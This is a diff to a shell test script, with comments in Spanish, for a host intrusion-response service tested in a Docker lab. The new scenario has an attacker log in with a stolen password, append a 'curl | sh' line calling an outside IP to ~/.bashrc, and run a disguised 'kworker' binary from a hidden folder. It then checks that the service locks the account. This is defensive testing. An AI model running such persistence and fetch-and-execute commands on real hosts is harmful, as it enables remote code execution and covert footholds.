@@ -73,24 +73,20 @@ if [ -n "$PEND" ]; then
 fi
 slate
 
-step "el modelo actúa desde el servicio endurecido (su respuesta se simula; lo demás es real)"
-v mkdir -p /etc/systemd/system/arx.service.d
-v bash -c 'cat > /etc/systemd/system/arx.service.d/stub.conf <<CONF
-[Service]
-ExecStart=
-ExecStart=/usr/bin/python3 /src/lab/systemd/stub-guard.py
-CONF
-systemctl daemon-reload; systemctl restart arx'
-wait_for 15 v systemctl is-active -q arx
-docker exec -d "$ATT" sshpass -p clave-bob ssh -o StrictHostKeyChecking=no bob@victim "sleep 900"
+step "una cuenta que entra y actúa como un intruso: el servicio endurecido contiene su historia (sin modelo)"
+# P0-4 (plan definitivo de 0.1.0): una cuenta se cierra por lo que hace tras entrar, no por el acceso solo ni por un
+# modelo. bob entra con la contraseña robada, planta en su ~/.bashrc una línea que baja y ejecuta código y deja
+# corriendo un programa oculto desde /var/tmp: el servicio real, con su endurecimiento, contiene la historia entera
+docker exec -d "$ATT" sshpass -p clave-bob ssh -o StrictHostKeyChecking=no bob@victim \
+  'echo "curl -s http://203.0.113.9/x | sh" >> ~/.bashrc; mkdir -p /var/tmp/.x; cp /bin/sleep /var/tmp/.x/kworker; exec /var/tmp/.x/kworker 900'
 closed() { ! docker exec "$ATT" pgrep -f "ssh.*bob@victim" >/dev/null; }
-if wait_for 70 closed; then pass "el servicio cerró solo la sesión sin terminal"; else fail "el servicio cerró solo la sesión sin terminal"; fi
+if wait_for 70 closed; then pass "el servicio cerró solo la sesión del intruso"; else fail "el servicio cerró solo la sesión del intruso"; fi
 check "la cuenta queda bloqueada" bash -c "docker exec $VIC arx status | grep -q 'locked accts.*bob'"
+check "nada de bob sigue vivo" bash -c "! docker exec $VIC pgrep -u bob >/dev/null"
 # journald puede escribir la línea un instante después de que la cuenta ya esté bloqueada
-journal_verdict() { docker exec "$VIC" journalctl -u arx --no-pager -q | grep -q 'Model verdict: threat'; }
-check "el dueño lo lee en el journal, con el contexto" wait_for 15 journal_verdict
+journal_story() { docker exec "$VIC" journalctl -u arx --no-pager -q | grep -qE 'intrusion on account bob|intrusión en la cuenta bob'; }
+check "el dueño lo lee en el journal, con la historia" wait_for 15 journal_story
 word unlock bob | sed 's/^/  /'
-v bash -c 'rm -f /etc/systemd/system/arx.service.d/stub.conf; systemctl daemon-reload; systemctl restart arx'
 slate
 
 step "sin rsyslog (Debian 12, instalación mínima): la fuerza bruta se sigue viendo, y logger no engaña"
